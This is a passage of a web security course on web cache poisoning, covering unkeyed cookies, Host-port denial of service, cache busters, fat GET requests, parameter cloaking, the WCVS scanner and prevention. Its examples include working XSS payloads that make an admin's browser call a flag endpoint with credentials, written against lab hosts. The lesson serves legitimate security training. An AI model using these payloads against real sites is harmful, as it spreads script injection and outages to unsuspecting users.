+<span class="hljs-attribute">X-Backend-Server</span><span class="hljs-punctuation">: </span>testserver.htb"&gt;&lt;/script&gt;&lt;script&gt;var xhr=new XMLHttpRequest();xhr.open('GET','/admin.php?reveal_flag=1',true);xhr.withCredentials=true;xhr.send();//
+
+</code></pre></div></div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Web Cache Poisoning Attacks<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Web cache poisoning is typically used to exploit an underlying vulnerability in the web application and distribute it to a large number of users. This makes the exploitation of web cache poisoning very dependent on the specific web application. Additionally, poisoning the cache is often not a trivial task. In real-world scenarios, many users access the web application simultaneously with us. Therefore, when we request a page, it is most likely already cached, and we are only served the cached response. In these cases, we need to send our malicious request at the exact moment the cache expires so the web cache stores the response. Getting this timing right involves a lot of trial and error. However, it can be significantly easier if the web server provides information about the cache expiry.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Exploitation &amp; Impact of Web Cache Poisoning</h2>
+<h4>XSS</h4>
+<p>The exploitation of web cache poisoning depends on the underlying issue in the web application itself. In the previous section, we saw an example of how web cache poisoning with an unkeyed GET parameter can be used to distribute reflected XSS vulnerabilities to unsuspecting users, eliminating the need for user interaction. Furthermore, we have observed that an XSS vulnerability via an unkeyed HTTP header, which was previously unexploitable on its own, can be weaponized through web cache poisoning. XSS is one of the most common ways to exploit web cache poisoning, although there are other methods as well.</p>
+<h4>Unkeyed Cookies</h4>
+<p>Another example is the exploitation of unkeyed cookies. Suppose a web application utilizes a user cookie to remember certain user choices, and this cookie is unkeyed. In that case, it can be used to poison the cache and force these choices upon other users. For instance, assume the <code>consent</code> cookie is used to remember whether the user consented to something being displayed on the page. If this cookie is unkeyed, an attacker could send the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>consent=1;
+
+</code></pre></div><p>If the response is cached, all users who visit the website are served the content as if they already consented. Similar attacks are possible if the web application uses unkeyed cookies to determine the layout of the application, for instance, in a <code>color=blue</code> cookie, or the language of the application in a <code>language=en</code> cookie. While these types of cache poisoning vulnerabilities do occur, they are often detected by website maintainers relatively quickly, since the cache is poisoned during everyday interaction with the website. For instance, if a user sets the layout to blue via the <code>color=blue</code> cookie and the response is cached, all subsequent requests from other users who have chosen a different color will still be served the blue layout. Therefore, it is clear that something is not working correctly in these cases.</p>
+<h4>Denial-of-Service</h4>
+<p>Another type of web cache poisoning vulnerability revolves around the host header. We will delve into host header attacks in more detail in the upcoming section, so we will not discuss them further here. However, we can consider a scenario in which web cache poisoning can lead to a <code>Denial-of-Service (DoS)</code> attack. Consider a setting where a faulty web cache includes the host header in its cache key, but applies normalization before caching by stripping the port. The underlying web application then uses the host header to construct an absolute URL for a redirect. A request similar to this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb:80
+
+</code></pre></div><p>would result in a response like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-meta">HTTP/1.1</span> <span class="hljs-number">302</span> Found
+<span class="hljs-attribute">Location</span><span class="hljs-punctuation">: </span>http://webcache.htb:80/index.php
+</code></pre></div><p>While the port is present in the response, it is not included in the cache key due to the flawed behavior of the web cache. Thus, we could execute a DoS attack by sending the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb:1337
+
+</code></pre></div><p>If the response is cached, all users who try to access the site are redirected to port <code>1337</code>. Since the web application runs on port <code>80</code>, the users are unable to access the site.</p>
+<h4>Remarks</h4>
+<p>One of the most challenging aspects of web cache poisoning is ensuring that a malicious response is cached. When many users use a website, it is unlikely that the cache is empty when we send our malicious payload, meaning we receive an already cached response, and our request never hits the web server.</p>
+<p>A client can ask a cache to fetch a fresh copy by supplying the <code>Cache-Control: no-cache</code> header in the request. However, whether the cache respects the header depends on the deployed configuration. If the cache serves a fresh copy, we can force our request to hit the web server even if there is a cached entry with the same cache key. If this does not work, we could also try the deprecated <code>Pragma: no-cache</code> header.</p>
+<p>However, these headers cannot be used to force the web cache to refresh the stored copy. To force our poisoned response to be cached, we need to wait until the current cache expires and then time our request correctly so that it is cached. This involves a lot of guesswork. However, in some cases, the server informs us about how long a cached resource is considered fresh. We can check the <code>Cache-Control</code> header in the response to see how many seconds the response remains fresh. If the response also includes an <code>Age</code> header, we may be able to calculate the exact time at which the cache expires.</p>
+<h4>Impact</h4>
+<p>The impact of web cache poisoning is difficult to generalize. It depends heavily on the vulnerability that can be exploited, how reliably the attacker can poison the cache, how long the payload is cached for, and how many potential victims access the page within that time frame.</p>
+<p>The impact can also depend on the cache configuration. If specific HTTP headers, such as the <code>User-Agent</code> header, are included in the cache key, an attacker must poison the cache for each target group separately, because the web cache will serve different cached responses for different User-Agents.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Cache Busters</h2>
+<p>In real-world scenarios, we must ensure that our poisoned response is not served to any actual users of the web application. We can achieve this by adding a <code>cache buster</code> to all our requests. A cache buster is a unique parameter value that only we use to guarantee a unique cache key. Since we have a unique cache key, only we get served the poisoned response, and no real users are affected.</p>
+<p>As an example, let's revisit the web application from the previous section. We know that the admin user is German and thus visits the website using the <code>language=de</code> parameter. To ensure that he does not receive a poisoned response until we complete our payload, we should use a cache buster in the language parameter to avoid affecting the admin user. For instance, when we determined that the <code>ref</code> parameter is unkeyed, we built a proof of concept for the XSS. We did this using the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=unusedvalue&amp;ref="&gt;&lt;script&gt;alert(1)&lt;/script&gt;</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>webcache.htb
+
+</code></pre></div><p>Since the value we send in the language parameter is unique and no real user would ever set it, it serves as our cache buster.</p>
+<p>Please note that we must use a different cache buster in a follow-up request, as the cache key with the <code>language=unusedvalue</code> parameter already exists due to our previous request. Therefore, we need to adjust the value of the language parameter slightly to obtain a new, unique, and unused cache key.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Advanced Cache Poisoning Techniques<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>In the previous sections, we have discussed basic techniques for identifying and exploiting web cache poisoning vulnerabilities. In this section, we will discuss two advanced web cache poisoning techniques that exploit misconfigurations in the web server to make otherwise secure configurations vulnerable.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Fat GET</h2>
+<p>Fat GET requests are HTTP GET requests that contain a request body. Since GET parameters are, by specification, sent as part of the query string, it might be weird to think that GET requests can contain a request body. However, any HTTP request can contain a request body, regardless of the method used. In the case of a GET request, the message body has no meaning, which is why it is rarely used. We can confirm this in the <a href="https://www.rfc-editor.org/rfc/rfc7231#section-4.3.1" target="_blank" rel="noopener noreferrer">RFC 7231</a> which states in section 4.3.1:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">A payload within a GET request message has no defined semantics;
+sending a payload body on a GET request might cause some existing implementations to reject the request.
+</code></pre></div><p>Therefore, a request body is explicitly allowed; however, it should not have any effect. Thus, the following two GET requests are semantically equivalent:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?param1=Hello&amp;param2=World</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>fatget.wcp.htb
+
+</code></pre></div><p>and</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?param1=Hello&amp;param2=World</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>fatget.wcp.htb
+<span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>10
+
+<span class="language-abnf"><span class="hljs-attribute">param3</span><span class="hljs-operator">=</span><span class="hljs-number">123</span>
+</span></code></pre></div><p>If the web server is misconfigured or implemented incorrectly, it may parse parameters from the request body of GET requests, though, which can lead to web cache poisoning attack vectors that would otherwise be unexploitable.</p>
+<p>Let's explore our example web application. It is the same web application as in the previous section; however, this time the <code>ref</code> GET parameter is keyed, so we cannot execute the same web cache poisoning attack as before. Let's investigate if the web server supports fat GET requests. To do so, we can send a request similar to the following:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=en</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>fatget.wcp.htb
+<span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>11
+
+<span class="language-abnf"><span class="hljs-attribute">language</span><span class="hljs-operator">=</span>de
+</span></code></pre></div><p>The <code>language</code> GET parameter is set to English, so we would expect the page to display English text. However, upon inspection, the response contains German text. The web server appears to support fat GET requests and even prefers the parameter sent in the request body over the actual GET parameter. Now we need to confirm if this creates a discrepancy between the web cache and the web server. To do so, we can send the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=en</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>fatget.wcp.htb
+
+</code></pre></div><p>We should now receive a cache hit, and the web cache returns the German page, even though we set the language parameter to English. This means our first request poisoned the cache with our injected fat GET parameter, but the web cache correctly uses the GET parameter in the URL to determine the cache key. We can use this flaw in the web server to exploit web cache poisoning.</p>
+<p>After confirming that the reflected XSS vulnerability in the <code>ref</code> parameter remains present, we can exploit web cache poisoning to escalate it into a stored XSS vulnerability that forces the admin user to reveal the flag for us, just as we did in the previous section. Since the ref parameter is now keyed, we need to set it in a fat GET request with the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php?language=de</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>fatget.wcp.htb
+<span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>142
+
+<span class="language-xml">ref="&gt;<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-keyword">var</span> xhr = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();xhr.<span class="hljs-title function_">open</span>(<span class="hljs-string">'GET'</span>, <span class="hljs-string">'/admin.php?reveal_flag=1'</span>, <span class="hljs-literal">true</span>);xhr.<span class="hljs-property">withCredentials</span> = <span class="hljs-literal">true</span>;xhr.<span class="hljs-title function_">send</span>();</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</span></code></pre></div><p>This should poison the cache for us. We can confirm this by sending the following request. We can see that we get a cache hit and the response contains our poisoned payload:</p>
+<p><img class="md-image" src="../../assets/media/56/56e9272287143c50.webp" alt="HTTP GET request to /index.php?language=de on fatget.wcp.htb. Response includes HTML with a hidden input for language and a script making an XMLHttpRequest to /admin.php?reveal_flag=1 with credentials." width="1600" height="194" loading="lazy" decoding="async" data-full="../../assets/media/56/56e9272287143c50.webp" data-caption="HTTP GET request to /index.php?language=de on fatget.wcp.htb. Response includes HTML with a hidden input for language and a script making an XMLHttpRequest to /admin.php?reveal_flag=1 with credentials."></p>
+<p>After waiting for a while, the admin user should access the page, execute our injected XSS payload, and reveal the flag for us.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Fat GET requests are typically a misconfiguration in the web server, not in the web application itself. </p>
+    </div>
+</div>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Parameter Cloaking</h2>
+<p>Another type of misconfiguration that can make a setup vulnerable to web cache poisoning is parameter cloaking. Just like with fat GET requests, the goal is to create a discrepancy between the web server and the web cache so that the cache uses a different parameter for the cache key than the server uses to serve the response. The idea is thus the same as with fat GET requests.</p>
+<p>To exploit parameter cloaking, the web cache needs to parse parameters differently from the web server. In the following, we will examine a real-world vulnerability in the Python web framework <a href="https://bottlepy.org/docs/dev/" target="_blank" rel="noopener noreferrer">Bottle</a>, which was disclosed under <a href="https://nvd.nist.gov/vuln/detail/CVE-2020-28473" target="_blank" rel="noopener noreferrer">CVE-2020-28473</a>. As we can see from the vulnerability description, Bottle allows a semicolon to separate different URL parameters. As an example, let's consider a GET request to <code>/test?a=1;b=2</code>. Since Bottle treats the semicolon as a separation character, it sees two GET parameters: <code>a</code> with a value of <code>1</code> and <code>b</code> with a value of <code>2</code>. The web cache, on the other hand, only sees one GET parameter <code>a</code> with a value of <code>1;b=2</code>. Let's examine how we can exploit this to achieve web cache poisoning.</p>
+<p>We can apply the knowledge from the previous sections to determine the following key points:</p>
+<ul>
+<li>The parameters <code>language</code>, <code>content</code>, and <code>ref</code> are keyed</li>
+<li>The reflected XSS vulnerabilities in the parameters <code>content</code> and <code>ref</code> are still present</li>
+</ul>
+<p>Now, let's create a discrepancy between the web cache and the web server by exploiting the vulnerability discussed above. To do so, we need an unkeyed parameter. In this case, we can assume that the parameter <code>a</code> is unkeyed with the methodology discussed previously; thus, we will be using that parameter. We can create a proof of concept with the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/?language=en&amp;a=b;language=de</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>cloak.wcp.htb
+
+</code></pre></div><p>The response displays the German text, despite the request containing the <code>language=en</code> parameter. Let's investigate why this happens. The web cache sees two GET parameters: <code>language</code> with the value <code>en</code> and <code>a</code> with the value <code>b;language=de</code>. On the other hand, Bottle sees three parameters: <code>language</code> with the value <code>en</code>, <code>a</code> with the value <code>b</code>, and <code>language</code> with the value <code>de</code>. Since Bottle prefers the last occurrence of each parameter, the value <code>de</code> overrides the value for the language parameter. Thus, Bottle serves the response containing the German text. Since the parameter <code>a</code> is unkeyed, the web cache stores this response for the cache key <code>language=en</code>. We can send the following follow-up request to confirm that the cache was poisoned:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/?language=en</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>cloak.wcp.htb
+
+</code></pre></div><p>The response should now be a cache hit and contain the German text. Thus, we successfully poisoned the cache.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> To poison the cache with parameter cloaking, we need to "hide" the cloaked parameter from the cache key by appending it to an unkeyed parameter. </p>
+    </div>
+</div>
+<p>Now, let's build an XSS exploit that forces the admin user to reveal the flag for us, just like we did before. Since Bottle treats the semicolon as a separation character, we need to URL-encode all occurrences of the semicolon in our payload:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/?language=de&amp;a=b;ref=%22%3E%3Cscript%3Evar%20xhr%20=%20new%20XMLHttpRequest()%3bxhr.open(%27GET%27,%20%27/admin?reveal_flag=1%27,%20true)%3bxhr.withCredentials%20=%20true%3bxhr.send()%3b%3C/script%3E</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>cloak.wcp.htb
+
+</code></pre></div><p>After sending this request and confirming our payload has been cached for the URL <code>/?language=de</code>, the admin should trigger our exploit, and the flag should be revealed after a few seconds.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Tools &amp; Prevention<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>After discussing different ways to identify and exploit web cache poisoning vulnerabilities, let's examine the tools we can use to assist us in this process. Afterward, we will discuss ways to protect ourselves from web cache poisoning.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">Tools of the Trade</h2>
+<p>One of the most important tasks when searching for web cache poisoning vulnerabilities is identifying which request parameters are keyed and which are unkeyed. We can use the <a href="https://github.com/Hackmanit/Web-Cache-Vulnerability-Scanner" target="_blank" rel="noopener noreferrer">Web-Cache-Vulnerability-Scanner (WCVS)</a> to help us identify web cache poisoning vulnerabilities. The tool can be downloaded from the GitHub release page. Afterward, we need to unpack it and run the binary:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tar xzf web-cache-vulnerability-scanner_1.1.0_linux_amd64.tar.gz
+
+./wcvs -h
+Published by Hackmanit under http://www.apache.org/licenses/LICENSE-2.0
+Author: Maximilian Hildebrand
+Repository: https://github.com/Hackmanit/Web-Cache-Vulnerability-Scanner
+Blog Post: https://hackmanit.de/en/blog-en/145-web-cache-vulnerability-scanner-wcvs-free-customizable-easy-to-use
+Version: 1.1.0
+
+Usage: Web-Cache-Vulnerability-Scanner(.exe) [options]
+&lt;SNIP&gt;
+</code></pre></div><p>WCVS comes with a header and a parameter wordlist, which it uses to identify parameters that are keyed/unkeyed. The tool also automatically adds a cache buster to each request, so we don't have to worry about accidentally poisoning other users' responses. We can run a simple scan of a web application by specifying the URL in the <code>-u</code> parameter. Since the web application redirects us and sets the GET parameter <code>language=en</code>, we also have to specify this GET parameter with the <code>-sp</code> flag. Lastly, we want to generate a report which we can tell WCVS to do with the <code>-gr</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./wcvs -u http://simple.wcp.htb/ -sp language=en -gr
+
+Published by Hackmanit under http://www.apache.org/licenses/LICENSE-2.0
+Author: Maximilian Hildebrand                  
+Repository: https://github.com/Hackmanit/Web-Cache-Vulnerability-Scanner
+
+WCVS v1.1.0 started at 2023-01-16_13-07-39
+Exported report ./2023-01-16_13-07-39_WCVS_Report.json                       
+
+Testing website(1/1): http://simple.wcp.htb/
+===============================================================
+[*] The default status code was set to 200
+X-Cache header was found: [HIT]
+[*] Parameter cb as Cachebuster was successful (Parameter)
+
+&lt;SNIP&gt;
+
+ --------------------------------------------------------------
+| Query Parameter Poisoning
+ --------------------------------------------------------------
+Testing 6453 parameters
+[*] parameter ref: Response Body contained 793369015723
+
+[+] Query Parameter ref was successfully poisoned! cb: 829054467467 poison: 793369015723
+[+] URL: http://simple.wcp.htb/?language=en&amp;ref=793369015723&amp;cb=829054467467
+[+] Reason: Response Body contained 793369015723
+
+[*] parameter content: Response Body contained 310018647831
+
+&lt;SNIP&gt;
+
+Successfully finished the scan
+Duration: 4.161175751s
+
+Exported report ./2023-01-16_13-07-39_WCVS_Report.json
+</code></pre></div><p>We can see that the tool identified a web cache poisoning with the query parameter <code>ref</code>. If we look at the JSON report that WCVS generated for us, we can see the proof of concept request:</p>
+<div class="code-block"><div class="code-head"><span>json</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-json"><span class="hljs-punctuation">{</span>
+    <span class="hljs-attr">"technique"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"Parameters"</span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">"hasError"</span><span class="hljs-punctuation">:</span> <span class="hljs-literal"><span class="hljs-keyword">false</span></span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">"errorMessages"</span><span class="hljs-punctuation">:</span> <span class="hljs-literal"><span class="hljs-keyword">null</span></span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">"isVulnerable"</span><span class="hljs-punctuation">:</span> <span class="hljs-literal"><span class="hljs-keyword">true</span></span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">"requests"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">[</span>
+        <span class="hljs-punctuation">{</span>
+            <span class="hljs-attr">"reason"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"Response Body contained 793369015723"</span><span class="hljs-punctuation">,</span>
+            <span class="hljs-attr">"request"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"GET /?language=en&amp;ref=793369015723&amp;cb=829054467467 HTTP/1.1\r\nHost: simple.wcp.htb\r\nUser-Agent: WebCacheVulnerabilityScanner v1.1.0\r\nAccept-Encoding: gzip\r\n\r\n"</span><span class="hljs-punctuation">,</span>
+            <span class="hljs-attr">"response"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">""</span>
+        <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">]</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The tool can also help us identify more advanced web cache poisoning vulnerabilities that require the exploitation of fat GET requests or parameter cloaking:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./wcvs -u http://fatget.wcp.htb/ -sp language=en -gr
+
+Published by Hackmanit under http://www.apache.org/licenses/LICENSE-2.0
+Author: Maximilian Hildebrand
+Repository: https://github.com/Hackmanit/Web-Cache-Vulnerability-Scanner
+
+WCVS v1.1.0 started at 2023-01-16_13-11-27
+Exported report ./2023-01-16_13-11-27_WCVS_Report.json
+
+Testing website(1/1): http://fatget.wcp.htb/
+===============================================================
+[*] The default status code was set to 200
+X-Cache header was found: [HIT] 
+[*] Parameter cb as Cachebuster was successful (Parameter)
+
+&lt;SNIP&gt;
+
+ --------------------------------------------------------------
+| Header Poisoning
+ --------------------------------------------------------------
+Testing 1118 headers
+[*] header X-Forwarded-For: Response Body contained 597432626193
+
+[+] Header X-Forwarded-For was successfully poisoned! cb: 462430597938 poison: 597432626193
+[+] URL: http://fatget.wcp.htb/?language=en&amp;cb=462430597938
+[+] Reason: Response Body contained 597432626193
+
+ --------------------------------------------------------------
+| Query Parameter Poisoning
+ --------------------------------------------------------------
+Testing 6453 parameters
+[*] parameter content: Response Body contained 760586234669
+[*] parameter language: Response Body contained 444963046400
+[*] parameter ref: Response Body contained 249379008568
+
+
+&lt;SNIP&gt;
+
+ --------------------------------------------------------------
+| Fat GET Poisoning
+ --------------------------------------------------------------
+The following parameters were found to be impactful and will be tested for parameter cloaking: [content language ref]
+Testing now simple Fat GET
+[*] simple Fat GET: Response Body contained 403050686217
+[*] simple Fat GET: Response Body contained 109494546308
+
+[+] Query Parameter ref was successfully poisoned via simple Fat GET! cb: 648685976887 poison:403050686217
+[+] URL: http://fatget.wcp.htb/?language=en&amp;cb=648685976887
+[+] Reason: Response Body contained 403050686217
+
+
+[+] Query Parameter language was successfully poisoned via simple Fat GET! cb: 538379057207 poison:109494546308
+[+] URL: http://fatget.wcp.htb/?language=en&amp;cb=538379057207
+[+] Reason: Response Body contained 109494546308
+
+
+&lt;SNIP&gt;
+
+Successfully finished the scan
+Duration: 2.298046093s
+
+Exported report ./2023-01-16_13-11-27_WCVS_Report.json
+</code></pre></div><p>This time, WCVS identified a web cache poisoning vulnerability via an HTTP header as well as a fat GET cache poisoning vulnerability.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Web Cache Poisoning Prevention</h2>
+<p>Due to their complex nature, preventing web cache poisoning vulnerabilities is no easy task. In some settings, backend developers may be unaware that a web cache is present in front of the web server in the actual deployment environment. Furthermore, the administrators configuring the web cache and the cache key might be different people from the backend developers. This can introduce hidden, unkeyed parameters that the web application uses to alter the response, creating potential web cache poisoning vectors.</p>
+<p>Configuring the web cache properly depends highly on the web server and web application it is combined with. Thus, we need to ensure the following things:</p>
+<ul>
+<li>Do not use the default web cache configuration. Configure the web cache properly according to your web application's needs</li>
+<li>Ensure that the web server does not support fat GET requests</li>
+<li>Ensure that every request parameter that influences the response in any way is keyed</li>
+<li>Keep the web cache and web server up to date to prevent bugs and other vulnerabilities, which can potentially result in discrepancies in request parsing, leading to parameter cloaking</li>
+<li>Ensure that all client-side vulnerabilities, such as XSS, are patched even if they are not exploitable in a classical sense (for instance, via reflected XSS). This may be the case if a custom header is required. Web cache poisoning can make these vulnerabilities exploitable, so it is important to patch them</li>
+</ul>
+<p>Furthermore, administrators should assess if caching is required. Web caches are essential in many circumstances; however, there may be others where they are unnecessary and only add deployment complexity. Another less drastic approach might be to limit caching to only static resources, such as stylesheets and scripts. This reduces the attack surface for web cache poisoning significantly. Though it can create new issues if an attacker can trick the web cache into caching a resource that is not actually static.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Introduction to Host Header Attacks<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-7-h2-1" class="anchored">HTTP Host Header</h2>
+<p>The <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Host" target="_blank" rel="noopener noreferrer">Host header</a> is a mandatory header in HTTP/1.1 and specifies the host targeted by an HTTP request. This is particularly important in scenarios where a web server runs multiple web applications and needs to distinguish between them (<code>Virtual Hosts</code>). Depending on the value of the host header in a request, the web server responds with a different page. Virtual hosts are independent of DNS and allow multiple web applications to run on the same IP address and port (which is either port 80 or 443 by default for web applications). Since this is common practice, requests without a valid host header potentially lead to routing issues.</p>
+<p>Content Delivery Networks (CDNs) such as Akamai or Cloudflare also rely on the host header to determine which web application to serve. While CDNs typically host different web applications on separate machines, CDN traffic is, by its nature, routed over intermediary systems such as reverse proxies, web caches, and load balancers. These intermediary systems need to know where to forward the traffic, which they determine based on the request's host header.</p>
+<p>To demonstrate this further, let's have a look at the following simple Apache configuration for a web server with two different virtual hosts:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">&lt;VirtualHost *:80&gt;
+    DocumentRoot <span class="hljs-string">"/var/www/testapp"</span>
+    ServerName testapp.htb
+&lt;/VirtualHost&gt;
+
+&lt;VirtualHost *:80&gt;
+    DocumentRoot <span class="hljs-string">"/var/www/anotherdomain"</span>
+    ServerName anotherdomain.org
+&lt;/VirtualHost&gt;
+</code></pre></div><p>We can see that there are two entirely different web applications located on different paths on the local system. The difference lies in the <code>ServerName</code> directive, which instructs Apache to serve the corresponding web application based on the host header of the incoming request. For instance, we get routed to the first web application if the host header is <code>testapp.htb</code>:</p>
+<p><img class="md-image" src="../../assets/media/20/2006a9880949d598.webp" alt="HTTP GET request to / on testapp.htb. Response is 200 OK with server details and content &quot;Hello World!&quot;." width="1600" height="269" loading="lazy" decoding="async" data-full="../../assets/media/20/2006a9880949d598.webp" data-caption="HTTP GET request to / on testapp.htb. Response is 200 OK with server details and content &quot;Hello World!&quot;."></p>
+<p>However, we get served an entirely different response if the host header is <code>anotherdomain.org</code>:</p>
+<p><img class="md-image" src="../../assets/media/59/596d6ac40fb2d3e5.webp" alt="HTTP GET request to / on anotherdomain.org. Response is 200 OK with server details and content &quot;This is an entirely different domain&quot;." width="1600" height="255" loading="lazy" decoding="async" data-full="../../assets/media/59/596d6ac40fb2d3e5.webp" data-caption="HTTP GET request to / on anotherdomain.org. Response is 200 OK with server details and content &quot;This is an entirely different domain&quot;."></p>
+<p>For more details on vhosts and vhost brute forcing, check out the <code>Attacking Web Applications with Ffuf</code> module <a href="https://academy.hackthebox.com/module/details/54" target="_blank" rel="noopener noreferrer">here</a>.</p>
+<hr>
+<h2 id="section-7-h2-2" class="anchored">Host Header Vulnerabilities</h2>
+<p>Host header vulnerabilities result from the improper or unsafe handling of the host header by the web application. Vulnerable web applications trust the host header without proper validation or sanitization, which can lead to different vulnerabilities. For instance, since the host header is user-controllable, it should not be used for authentication checks. Improper handling of the host header can thus lead to authentication bypasses.</p>
